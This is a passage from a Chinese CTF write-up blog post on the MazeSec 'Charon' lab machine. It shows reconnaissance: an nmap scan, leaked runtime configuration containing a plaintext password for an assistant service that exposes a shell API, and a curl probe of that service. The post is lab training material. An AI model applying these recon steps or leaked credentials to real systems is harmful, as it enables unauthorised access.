@@ -1,0 +1,1542 @@
+<!DOCTYPE html>
+<html lang="zh-cn" dir="ltr">
+    <head><meta charset='utf-8'>
+<meta name='viewport' content='width=device-width, initial-scale=1'><meta name='description' content="Charon 靶机来源：MazeSec（https://maze-sec.com/） 作者：倒春寒 系统：Linux 难度：Easy 测试：群主 信息收集 端口探测">
+<title>MazeSec Charon</title>
+
+<link rel='canonical' href='https://Sp1ke-sec.github.io/p/mazesec-charon/'>
+
+<link rel="stylesheet" href="/scss/style.min.3dc2b87862416cdfa498393fe10f71a7856c63450472efbab1e94150643be501.css"><meta property='og:title' content="MazeSec Charon">
+<meta property='og:description' content="Charon 靶机来源：MazeSec（https://maze-sec.com/） 作者：倒春寒 系统：Linux 难度：Easy 测试：群主 信息收集 端口探测">
+<meta property='og:url' content='https://Sp1ke-sec.github.io/p/mazesec-charon/'>
+<meta property='og:site_name' content='Sp1ke-sec 安全博客'>
+<meta property='og:type' content='article'><meta property='article:section' content='Post' /><meta property='article:published_time' content='2026-12-09T16:16:58&#43;08:00'/><meta property='article:modified_time' content='2026-12-09T16:16:58&#43;08:00'/>
+<meta name="twitter:title" content="MazeSec Charon">
+<meta name="twitter:description" content="Charon 靶机来源：MazeSec（https://maze-sec.com/） 作者：倒春寒 系统：Linux 难度：Easy 测试：群主 信息收集 端口探测">
+    <link rel="shortcut icon" href="/favicon.ico" />
+
+  
+
+
+    </head>
+    <body class="
+    article-page
+    ">
+    <script>
+        (function() {
+            const colorSchemeKey = 'StackColorScheme';
+            if(!localStorage.getItem(colorSchemeKey)){
+                localStorage.setItem(colorSchemeKey, "auto");
+            }
+        })();
+    </script><script>
+    (function() {
+        const colorSchemeKey = 'StackColorScheme';
+        const colorSchemeItem = localStorage.getItem(colorSchemeKey);
+        const supportDarkMode = window.matchMedia('(prefers-color-scheme: dark)').matches === true;
+
+        if (colorSchemeItem == 'dark' || colorSchemeItem === 'auto' && supportDarkMode) {
+            
+
+            document.documentElement.dataset.scheme = 'dark';
+        } else {
+            document.documentElement.dataset.scheme = 'light';
+        }
+    })();
+</script>
+<div class="container main-container flex on-phone--column extended"><aside class="sidebar left-sidebar sticky ">
+    <button class="hamburger hamburger--spin" type="button" id="toggle-menu" aria-label="切换菜单">
+        <span class="hamburger-box">
+            <span class="hamburger-inner"></span>
+        </span>
+    </button>
+
+    <header>
+        
+            
+            <figure class="site-avatar">
+                <a href="/">
+                
+                    
+                    
+                    
+                        
+                        <img src="/img/avatar_hu1489495842607495246.jpg" width="300"
+                            height="300" class="site-logo" loading="lazy" alt="Avatar">
+                    
+                
+                </a>
+                
+                    <span class="emoji">🚭</span>
+                
+            </figure>
+            
+        
+        
+        <div class="site-meta">
+            <h1 class="site-name"><a href="/">Sp1ke-sec 安全博客</a></h1>
+            <h2 class="site-description">这里是 Sp1ke-sec</h2>
+        </div>
+    </header><ol class="menu-social">
+            
+                <li>
+                    <a 
+                        href='https://github.com/Sp1ke-sec'
+                        target="_blank"
+                        title="GitHub"
+                        rel="me"
+                    >
+                        
+                        
+                            <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-brand-github" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z" fill="none"/>
+  <path d="M9 19c-4.3 1.4 -4.3 -2.5 -6 -3m12 5v-3.5c0 -1 .1 -1.4 -.5 -2c2.8 -.3 5.5 -1.4 5.5 -6a4.6 4.6 0 0 0 -1.3 -3.2a4.2 4.2 0 0 0 -.1 -3.2s-1.1 -.3 -3.5 1.3a12.3 12.3 0 0 0 -6.2 0c-2.4 -1.6 -3.5 -1.3 -3.5 -1.3a4.2 4.2 0 0 0 -.1 3.2a4.6 4.6 0 0 0 -1.3 3.2c0 4.6 2.7 5.7 5.5 6c-.6 .6 -.6 1.2 -.5 2v3.5" />
+</svg>
+
+
+
+                        
+                    </a>
+                </li>
+            
+        </ol><ol class="menu" id="main-menu">
+        
+        
+        
+        <li >
+            <a href='/' >
+                
+                
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-home" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <polyline points="5 12 3 12 12 3 21 12 19 12" />
+  <path d="M5 12v7a2 2 0 0 0 2 2h10a2 2 0 0 0 2 -2v-7" />
+  <path d="M9 21v-6a2 2 0 0 1 2 -2h2a2 2 0 0 1 2 2v6" />
+</svg>
+
+
+
+                
+                <span>主页</span>
+            </a>
+        </li>
+        
+        
+        <li >
+            <a href='/%E5%85%B3%E4%BA%8E/' >
+                
+                
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-user" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="12" cy="7" r="4" />
+  <path d="M6 21v-2a4 4 0 0 1 4 -4h4a4 4 0 0 1 4 4v2" />
+</svg>
+
+
+
+                
+                <span>关于</span>
+            </a>
+        </li>
+        
+        
+        <li >
+            <a href='/archives/' >
+                
+                
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-archive" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <rect x="3" y="4" width="18" height="4" rx="2" />
+  <path d="M5 8v10a2 2 0 0 0 2 2h10a2 2 0 0 0 2 -2v-10" />
+  <line x1="10" y1="12" x2="14" y2="12" />
+</svg>
+
+
+
+                
+                <span>归档</span>
+            </a>
+        </li>
+        
+        
+        <li >
+            <a href='/search/' >
+                
+                
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-search" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="10" cy="10" r="7" />
+  <line x1="21" y1="21" x2="15" y2="15" />
+</svg>
+
+
+
+                
+                <span>搜索</span>
+            </a>
+        </li>
+        
+        
+        <li >
+            <a href='/%E5%8F%8B%E6%83%85%E9%93%BE%E6%8E%A5/' >
+                
+                
+                
+                    <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-link" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <path d="M10 14a3.5 3.5 0 0 0 5 0l4 -4a3.5 3.5 0 0 0 -5 -5l-.5 .5" />
+  <path d="M14 10a3.5 3.5 0 0 0 -5 0l-4 4a3.5 3.5 0 0 0 5 5l.5 -.5" />
+</svg>
+
+
+
+                
+                <span>友情链接</span>
+            </a>
+        </li>
+        
+        <li class="menu-bottom-section">
+            <ol class="menu">
+
+                
+                    <li id="dark-mode-toggle">
+                        <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-toggle-left" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="8" cy="12" r="2" />
+  <rect x="2" y="6" width="20" height="12" rx="6" />
+</svg>
+
+
+
+                        <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-toggle-right" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="16" cy="12" r="2" />
+  <rect x="2" y="6" width="20" height="12" rx="6" />
+</svg>
+
+
+
+                        <span>暗色模式</span>
+                    </li>
+                
+            </ol>
+        </li>
+    </ol>
+</aside>
+
+    <aside class="sidebar right-sidebar sticky">
+        
+            
+                
+    <section class="widget archives">
+        <div class="widget-icon">
+            <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-hash" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <line x1="5" y1="9" x2="19" y2="9" />
+  <line x1="5" y1="15" x2="19" y2="15" />
+  <line x1="11" y1="4" x2="7" y2="20" />
+  <line x1="17" y1="4" x2="13" y2="20" />
+</svg>
+
+
+
+        </div>
+        <h2 class="widget-title section-title">目录</h2>
+        
+        <div class="widget--toc">
+            <nav id="TableOfContents">
+  <ol>
+    <li><a href="#信息收集">信息收集</a>
+      <ol>
+        <li><a href="#端口探测">端口探测</a></li>
+        <li><a href="#web-探测">Web 探测</a></li>
+      </ol>
+    </li>
+  </ol>
+</nav>
+        </div>
+    </section>
+
+            
+        
+    </aside>
+
+
+            <main class="main full-width">
+    <article class="main-article">
+    <header class="article-header">
+
+    <div class="article-details">
+    
+    <header class="article-category">
+        
+            <a href="/categories/mazesec/" style="background-color: #2a9d8f; color: #fff;">
+                MazeSec
+            </a>
+        
+            <a href="/categories/easy/" >
+                Easy
+            </a>
+        
+    </header>
+    
+
+    <div class="article-title-wrapper">
+        <h2 class="article-title">
+            <a href="/p/mazesec-charon/">MazeSec Charon</a>
+        </h2>
+    
+        
+    </div>
+
+    
+    
+    
+    
+    <footer class="article-time">
+        
+            <div>
+                <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-calendar-time" width="56" height="56" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <path d="M11.795 21h-6.795a2 2 0 0 1 -2 -2v-12a2 2 0 0 1 2 -2h12a2 2 0 0 1 2 2v4" />
+  <circle cx="18" cy="18" r="4" />
+  <path d="M15 3v4" />
+  <path d="M7 3v4" />
+  <path d="M3 11h16" />
+  <path d="M18 16.496v1.504l1 1" />
+</svg>
+                <time class="article-time--published">2026-12-09</time>
+            </div>
+        
+
+        
+            <div>
+                <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-clock" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="12" cy="12" r="9" />
+  <polyline points="12 7 12 12 15 15" />
+</svg>
+
+
+
+                <time class="article-time--reading">
+                    阅读时长: 7 分钟
+                </time>
+            </div>
+        
+    </footer>
+    
+
+    
+</div>
+
+</header>
+
+    <section class="article-content">
+    
+    
+    <h1 id="charon">Charon
+</h1><p>靶机来源：MazeSec（https://maze-sec.com/）</p>
+<p>作者：倒春寒</p>
+<p>系统：Linux</p>
+<p>难度：Easy</p>
+<p>测试：群主</p>
+<h2 id="信息收集">信息收集
+</h2><h3 id="端口探测">端口探测
+</h3><div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span><span class="lnt">31
+</span><span class="lnt">32
+</span><span class="lnt">33
+</span><span class="lnt">34
+</span><span class="lnt">35
+</span><span class="lnt">36
+</span><span class="lnt">37
+</span><span class="lnt">38
+</span><span class="lnt">39
+</span><span class="lnt">40
+</span><span class="lnt">41
+</span><span class="lnt">42
+</span><span class="lnt">43
+</span><span class="lnt">44
+</span><span class="lnt">45
+</span><span class="lnt">46
+</span><span class="lnt">47
+</span><span class="lnt">48
+</span><span class="lnt">49
+</span><span class="lnt">50
+</span><span class="lnt">51
+</span><span class="lnt">52
+</span><span class="lnt">53
+</span><span class="lnt">54
+</span><span class="lnt">55
+</span><span class="lnt">56
+</span><span class="lnt">57
+</span><span class="lnt">58
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Charon<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# nmap -Pn -sV -sC --min-rate <span class="m">2000</span> -p- 10.218.173.106
+</span></span><span class="line"><span class="cl">Starting Nmap 7.99 <span class="o">(</span> https://nmap.org <span class="o">)</span> at 2026-12-09 03:04 +0000
+</span></span><span class="line"><span class="cl">Nmap scan report <span class="k">for</span> localhost <span class="o">(</span>10.218.173.106<span class="o">)</span>
+</span></span><span class="line"><span class="cl">Host is up <span class="o">(</span>0.0036s latency<span class="o">)</span>.
+</span></span><span class="line"><span class="cl">Not shown: <span class="m">65533</span> closed tcp ports <span class="o">(</span>reset<span class="o">)</span>
+</span></span><span class="line"><span class="cl">PORT     STATE SERVICE    VERSION
+</span></span><span class="line"><span class="cl">22/tcp   open  ssh        OpenSSH 10.3 <span class="o">(</span>protocol 2.0<span class="o">)</span>
+</span></span><span class="line"><span class="cl">8080/tcp open  http-proxy crewdesk-portal/1.4 Python/3.12.16
+</span></span><span class="line"><span class="cl"><span class="p">|</span>_http-title: crewdesk <span class="se">\x</span>C2<span class="se">\x</span>B7 <span class="se">\x</span>E5<span class="se">\x</span>9B<span class="se">\x</span>A2<span class="se">\x</span>E9<span class="se">\x</span>98<span class="se">\x</span>9F<span class="se">\x</span>E7<span class="se">\x</span>BC<span class="se">\x</span>96<span class="se">\x</span>E7<span class="se">\x</span>A0<span class="se">\x</span>81<span class="se">\x</span>E5<span class="se">\x</span>8A<span class="se">\x</span>A9<span class="se">\x</span>E6<span class="se">\x</span>89<span class="se">\x</span>8B<span class="se">\x</span>E6<span class="se">\x</span>8E<span class="se">\x</span>A7<span class="se">\x</span>E5<span class="se">\x</span>88<span class="se">\x</span>B6<span class="se">\x</span>E5<span class="se">\x</span>8F<span class="se">\x</span>B0
+</span></span><span class="line"><span class="cl"><span class="p">|</span>_http-server-header: crewdesk-portal/1.4 Python/3.12.16
+</span></span><span class="line"><span class="cl"><span class="p">|</span> fingerprint-strings: 
+</span></span><span class="line"><span class="cl"><span class="p">|</span>   GetRequest: 
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     HTTP/1.1 <span class="m">200</span> OK
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     Server: crewdesk-portal/1.4 Python/3.12.16
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     Date: Wed, <span class="m">09</span> Dec <span class="m">2026</span> 03:05:12 GMT
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     Content-Type: text/html<span class="p">;</span> <span class="nv">charset</span><span class="o">=</span>utf-8
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     Content-Length: <span class="m">3663</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     &lt;!doctype html&gt;
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     &lt;html <span class="nv">lang</span><span class="o">=</span><span class="s2">&#34;zh-CN&#34;</span>&gt;
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     &lt;head&gt;
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     &lt;meta <span class="nv">charset</span><span class="o">=</span><span class="s2">&#34;utf-8&#34;</span>&gt;
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     &lt;meta <span class="nv">name</span><span class="o">=</span><span class="s2">&#34;viewport&#34;</span> <span class="nv">content</span><span class="o">=</span><span class="s2">&#34;width=device-width,initial-scale=1&#34;</span>&gt;
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     &lt;title&gt;crewdesk 
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     &lt;/title&gt;
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     &lt;style&gt;
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     body<span class="o">{</span>margin:0<span class="p">;</span>font:14px/1.6 -apple-system,<span class="s2">&#34;Segoe UI&#34;</span>,system-ui,sans-serif<span class="p">;</span>background:#101319<span class="p">;</span>color:#d7dde7<span class="o">}</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     header<span class="o">{</span>padding:14px 24px<span class="p">;</span>border-bottom:1px solid <span class="c1">#232a36;display:flex;gap:14px;align-items:baseline}</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     h1<span class="o">{</span>font-size:16px<span class="p">;</span>margin:0<span class="p">;</span>letter-spacing:.01em<span class="o">}</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     .sub<span class="o">{</span>color:#79839a<span class="p">;</span>font-size:12px<span class="o">}</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     main<span class="o">{</span>max-width:980px<span class="p">;</span>margin:0 auto<span class="p">;</span>padding:26px 24px 60px<span class="o">}</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     section<span class="o">{</span>margin-bottom:30px<span class="o">}</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     h2<span class="o">{</span>font-size:12px<span class="p">;</span>text-transform:uppercase<span class="p">;</span>letter-spacing:.09em<span class="p">;</span>color:#79839a<span class="p">;</span>margin:0 <span class="m">0</span> 10px<span class="p">;</span>font-weight:600<span class="o">}</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     table<span class="o">{</span>width:100%<span class="p">;</span>border-collapse:collapse<span class="p">;</span>font-siz
+</span></span><span class="line"><span class="cl"><span class="p">|</span>   HTTPOptions: 
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     HTTP/1.1 <span class="m">501</span> Unsupported method <span class="o">(</span><span class="s1">&#39;OPTIONS&#39;</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     Server: crewdesk-portal/1.4 Python/3.12.16
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     Date: Wed, <span class="m">09</span> Dec <span class="m">2026</span> 03:05:12 GMT
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     Connection: close
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     Content-Type: text/html<span class="p">;</span><span class="nv">charset</span><span class="o">=</span>utf-8
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     Content-Length: <span class="m">360</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     &lt;!DOCTYPE HTML&gt;
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     &lt;html <span class="nv">lang</span><span class="o">=</span><span class="s2">&#34;en&#34;</span>&gt;
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     &lt;head&gt;
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     &lt;meta <span class="nv">charset</span><span class="o">=</span><span class="s2">&#34;utf-8&#34;</span>&gt;
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     &lt;title&gt;Error response&lt;/title&gt;
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     &lt;/head&gt;
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     &lt;body&gt;
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     &lt;h1&gt;Error response&lt;/h1&gt;
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     &lt;p&gt;Error code: 501&lt;/p&gt;
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     &lt;p&gt;Message: Unsupported method <span class="o">(</span><span class="s1">&#39;OPTIONS&#39;</span><span class="o">)</span>.&lt;/p&gt;
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     &lt;p&gt;Error code explanation: <span class="m">501</span> - Server does not support this operation.&lt;/p&gt;
+</span></span><span class="line"><span class="cl"><span class="p">|</span>     &lt;/body&gt;
+</span></span><span class="line"><span class="cl"><span class="p">|</span>_    &lt;/html&gt;
+</span></span><span class="line"><span class="cl">MAC Address: 08:00:27:10:02:29 <span class="o">(</span>Oracle VirtualBox virtual NIC<span class="o">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+</span></span><span class="line"><span class="cl">Nmap <span class="k">done</span>: <span class="m">1</span> IP address <span class="o">(</span><span class="m">1</span> host up<span class="o">)</span> scanned in 104.92 seconds
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h3 id="web-探测">Web 探测
+</h3><p>访问 <code>http://10.218.173.106:8080/</code>。</p>
+<p><img src="/p/mazesec-charon/assets/image-20261205191501895.png"
+	width="2559"
+	height="1330"
+	srcset="/p/mazesec-charon/assets/image-20261205191501895_hu6611594313748672702.png 480w, /p/mazesec-charon/assets/image-20261205191501895_hu5983518175105773843.png 1024w"
+	loading="lazy"
+	
+		alt="image-20261205191501895"
+	
+	
+		class="gallery-image" 
+		data-flex-grow="192"
+		data-flex-basis="461px"
+	
+></p>
+<p>根据页面上方的 <strong>内部依赖</strong>，可知存在三个服务，分别是 assistantd（assistant:4096）、sandbox（sandbox:8080）、model（model:8000）。</p>
+<p>而下方的 <strong>运行活动</strong> 暴露了一些配置信息，比较敏感的信息有：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">--- runtime context ---
+</span></span><span class="line"><span class="cl"><span class="nv">ASSISTANT_SERVER_USER</span><span class="o">=</span>assistant
+</span></span><span class="line"><span class="cl"><span class="nv">ASSISTANT_SERVER_PASSWORD</span><span class="o">=</span>qriRdligFy9ikHFmGY
+</span></span><span class="line"><span class="cl"><span class="nv">SANDBOX_URL</span><span class="o">=</span>http://sandbox:8080
+</span></span><span class="line"><span class="cl"><span class="nv">MODEL_URL</span><span class="o">=</span>http://model:8000
+</span></span><span class="line"><span class="cl"><span class="nv">PORTAL_URL</span><span class="o">=</span>http://portal:8080
+</span></span><span class="line"><span class="cl"><span class="nv">HOSTNAME</span><span class="o">=</span>5478e4f9c827
+</span></span><span class="line"><span class="cl"><span class="nv">HOME</span><span class="o">=</span>/home/agent
+</span></span><span class="line"><span class="cl"><span class="nv">PATH</span><span class="o">=</span>/usr/local/bin:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+</span></span><span class="line"><span class="cl">--- end runtime context ---
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="o">[</span>2026-11-28T16:11:27Z<span class="o">]</span> -- ops bridge --
+</span></span><span class="line"><span class="cl"><span class="o">[</span>2026-11-28T16:11:27Z<span class="o">]</span> listen: 0.0.0.0:4096
+</span></span><span class="line"><span class="cl"><span class="o">[</span>2026-11-28T16:11:27Z<span class="o">]</span> auth: basic ASSISTANT_SERVER_USER / ASSISTANT_SERVER_PASSWORD
+</span></span><span class="line"><span class="cl"><span class="o">[</span>2026-11-28T16:11:27Z<span class="o">]</span> route: GET  /healthz
+</span></span><span class="line"><span class="cl"><span class="o">[</span>2026-11-28T16:11:27Z<span class="o">]</span> route: GET  /api/info
+</span></span><span class="line"><span class="cl"><span class="o">[</span>2026-11-28T16:11:27Z<span class="o">]</span> route: POST /api/shell
+</span></span><span class="line"><span class="cl"><span class="o">[</span>2026-11-28T16:11:27Z<span class="o">]</span> route: GET  /api/shell/&lt;id&gt;/output
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="o">[</span>2026-12-05T11:13:05Z<span class="o">]</span> -- endpoint probes --
+</span></span><span class="line"><span class="cl"><span class="o">[</span>2026-12-05T11:13:05Z<span class="o">]</span> probe portal http://portal:8080
+</span></span><span class="line"><span class="cl"><span class="o">[</span>2026-12-05T11:13:05Z<span class="o">]</span>   status <span class="m">200</span>
+</span></span><span class="line"><span class="cl"><span class="o">[</span>2026-12-05T11:13:05Z<span class="o">]</span> probe sandbox http://sandbox:8080
+</span></span><span class="line"><span class="cl"><span class="o">[</span>2026-12-05T11:13:05Z<span class="o">]</span>   status <span class="m">200</span>
+</span></span><span class="line"><span class="cl"><span class="o">[</span>2026-12-05T11:13:05Z<span class="o">]</span> probe model http://model:8000
+</span></span><span class="line"><span class="cl"><span class="o">[</span>2026-12-05T11:13:05Z<span class="o">]</span>   status <span class="m">000</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>现在我习惯在<strong>目录扫描之前</strong>，先看一下访问 Web 页面时产生的数据包。</p>
+<p><img src="/p/mazesec-charon/assets/image-20261209111233959.png"
+	width="1243"
+	height="361"
+	srcset="/p/mazesec-charon/assets/image-20261209111233959_hu2617760001283241504.png 480w, /p/mazesec-charon/assets/image-20261209111233959_hu13545899516450495874.png 1024w"
+	loading="lazy"
+	
+		alt="image-20261209111233959"
+	
+	
+		class="gallery-image" 
+		data-flex-grow="344"
+		data-flex-basis="826px"
+	
+></p>
+<p><code>/api/portal/session</code> 是生成 Session；<code>/api/portal/deps</code> 是内部依赖；<code>/api/portal/activity</code> 为活动日志。</p>
+<p>由于我们当前访问的是 <code>http://10.218.173.106:8080/</code>，开放的端口为 8080. 而通过活动日志可知，门户的 URL 为 <code>http://portal:8080</code>，说明我们当前所在服务为 portal。</p>
+<p>而比较突兀的一个数据包是 <code>GET /assistant/healthz</code>，结合日志信息可知，这个 <code>/assistant</code> 应该是提供一个访问 <code>http://assistant:4096</code> 的接口。</p>
+<p>对 <code>/assistant/api/info</code> 进行访问。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Charon<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# curl -v -X GET http://10.218.173.106:8080/assistant/api/info         
+</span></span><span class="line"><span class="cl">Note: Unnecessary use of -X or --request, GET is already inferred.
+</span></span><span class="line"><span class="cl">*   Trying 10.218.173.106:8080...
+</span></span><span class="line"><span class="cl">* Established connection to 10.218.173.106 <span class="o">(</span>10.218.173.106 port 8080<span class="o">)</span> from 10.218.173.70 port <span class="m">40660</span> 
+</span></span><span class="line"><span class="cl">* using HTTP/1.x
+</span></span><span class="line"><span class="cl">&gt; GET /assistant/api/info HTTP/1.1
+</span></span><span class="line"><span class="cl">&gt; Host: 10.218.173.106:8080
+</span></span><span class="line"><span class="cl">&gt; User-Agent: curl/8.20.0
+</span></span><span class="line"><span class="cl">&gt; Accept: */*
+</span></span><span class="line"><span class="cl">&gt; 
+</span></span><span class="line"><span class="cl">* Request completely sent off
+</span></span><span class="line"><span class="cl">&lt; HTTP/1.1 <span class="m">401</span> Unauthorized
+</span></span><span class="line"><span class="cl">&lt; Server: crewdesk-portal/1.4 Python/3.12.16
+</span></span><span class="line"><span class="cl">&lt; Date: Wed, <span class="m">09</span> Dec <span class="m">2026</span> 03:18:02 GMT
+</span></span><span class="line"><span class="cl">&lt; Content-Type: application/json
+</span></span><span class="line"><span class="cl">&lt; Content-Length: <span class="m">35</span>
+</span></span><span class="line"><span class="cl">&lt; 
+</span></span><span class="line"><span class="cl">* Connection <span class="c1">#0 to host 10.218.173.106:8080 left intact</span>
+</span></span><span class="line"><span class="cl"><span class="o">{</span><span class="s2">&#34;error&#34;</span>:<span class="s2">&#34;authentication required&#34;</span><span class="o">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
